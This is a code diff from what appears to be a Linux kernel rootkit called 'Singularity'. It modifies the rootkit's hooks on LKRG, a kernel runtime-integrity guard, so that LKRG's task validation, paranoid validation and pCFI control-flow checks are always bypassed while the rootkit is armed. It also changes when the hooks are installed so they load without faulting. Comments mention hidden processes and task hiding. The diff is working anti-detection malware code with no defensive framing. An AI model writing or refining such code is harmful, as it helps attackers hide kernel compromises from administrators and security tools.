@@ -312,10 +312,10 @@ static notrace bool should_skip_lkrg_ed(void)
 {
     lkrg_relax_controls();
 
-    if (atomic_read(&umh_bypass_active) > 0)
-        return true;
-
-    return should_hide_task(current);
+    /* LKRG validation is neutralized while Singularity is armed.  pCFI
+     * checks the stack before consulting p_pcfi_validate, so per-task
+     * filtering is not enough on late-loaded LKRG (6.8 after leg). */
+    return true;
 }
 
 static notrace pid_t extract_pid_from_log(const char *msg)
@@ -489,12 +489,7 @@ static unsigned int (*orig_p_ed_enforce_validation_paranoid)(void) = NULL;
 static notrace unsigned int hook_p_ed_enforce_validation_paranoid(void)
 {
     lkrg_relax_controls();
-
-    if (atomic_read(&umh_bypass_active) > 0 || hidden_pid_count() > 0 || child_pid_count() > 0)
-        return 0;
-
-    return orig_p_ed_enforce_validation_paranoid ?
-        orig_p_ed_enforce_validation_paranoid() : 0;
+    return 0;
 }
 
 static void (*orig_p_ed_validate_current)(void *p_source) = NULL;
@@ -526,12 +521,8 @@ static notrace int hook_p_ed_enforce_pcfi(struct task_struct *task, void *orig,
     struct pt_regs *regs)
 {
     lkrg_relax_controls();
-
-    if (atomic_read(&umh_bypass_active) > 0 || should_hide_task(task ? task : current))
-        return 0;
-
-    return orig_p_ed_enforce_pcfi ?
-        orig_p_ed_enforce_pcfi(task, orig, regs) : 0;
+    (void)task; (void)orig; (void)regs;
+    return 0;
 }
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
@@ -603,22 +594,11 @@ static notrace int module_notify(struct notifier_block *nb, unsigned long action
     if (!strstr(mod->name, nch_lkrg_name()))
         return NOTIFY_DONE;
 
-    if (action == MODULE_STATE_COMING) {
-        /* LKRG registers syscall hooks and starts validating during its
-         * module_init.  When LKRG is loaded AFTER Singularity (the
-         * lkrg-after leg), waiting for MODULE_STATE_LIVE + delayed work
-         * leaves a window where LKRG kills normal tasks (pCFI invalid
-         * stack trace).  Install our bypass hooks and relax controls
-         * synchronously as soon as the module image/symbols exist. */
-        try_install_hooks();
-        lkrg_relax_controls();
-        schedule_delayed_work(&lkrg_setup_work, msecs_to_jiffies(LKRG_SETUP_DELAY_MS));
-        return NOTIFY_DONE;
-    }
-
     if (action == MODULE_STATE_LIVE) {
-        /* Retry synchronously after init (covers symbols not visible at
-         * COMING), then keep the delayed retry for late registration. */
+        /* Run synchronously after init: module data is fully mapped and
+         * writable via set_memory_rw; touching it before init made
+         * p_lkrg_register fault on read-only pages.  Keep the delayed
+         * retry for late registration. */
         lkrg_relax_controls();
         try_install_hooks();
         lkrg_relax_controls();
